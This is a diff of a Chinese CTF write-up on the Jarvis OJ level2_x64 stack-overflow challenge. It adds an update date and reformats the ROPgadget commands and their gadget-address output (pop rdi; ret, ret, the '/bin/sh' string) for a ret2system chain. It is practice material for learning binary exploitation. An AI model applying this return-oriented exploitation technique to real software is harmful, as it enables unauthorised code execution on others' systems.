@@ -1,6 +1,7 @@
 ---
 title: pwn解题-jarvisoj_level2_x64
 date: 2026-12-02 19:05:21
+updated: 2026-12-07 11:29:38
 description: Jarvis OJ 的 64 位栈溢出：程序里就有 system，静态编译进了 /bin/sh 字符串，用 pop rdi; ret 把参数塞进 rdi，再 ret 对齐栈，最后跳 system 拿 shell。
 categories: CTF
 tags:
@@ -53,9 +54,17 @@ strings chall | grep '/bin/sh'
 
 ```bash
 ROPgadget --binary chall | grep 'pop rdi'
-0x00000000004006b3 : pop rdi ; ret
+```
 
+```text
+0x00000000004006b3 : pop rdi ; ret
+```
+
+```bash
 ROPgadget --binary chall | grep 'ret$'
+```
+
+```text
 0x00000000004004a1 : ret
 ```
 
@@ -65,6 +74,9 @@ ROPgadget --binary chall | grep 'ret$'
 
 ```bash
 ROPgadget --binary chall --string '/bin/sh'
+```
+
+```text
 0x0000000000600a90 : /bin/sh
 ```
 
